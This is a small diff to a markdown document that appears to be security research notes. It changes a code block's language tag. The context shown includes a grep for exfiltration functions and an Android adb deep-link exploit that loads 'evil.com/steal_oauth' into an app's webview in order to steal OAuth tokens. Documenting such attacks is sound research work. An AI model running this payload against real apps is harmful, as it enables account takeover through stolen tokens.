@@ -233,7 +233,7 @@ grep -r "fetch\|XMLHttpRequest\|img.src\|script.src" callback_page.html
 ```
 
 ### Mobile Deep Link Exploit (Android)
-```bash
+```text
 # ADB exploit for push_notification_webview deeplink
 adb shell am start -a android.intent.action.VIEW \
   -d "target-app://push_notification_webview?url=https://evil.com/steal_oauth"
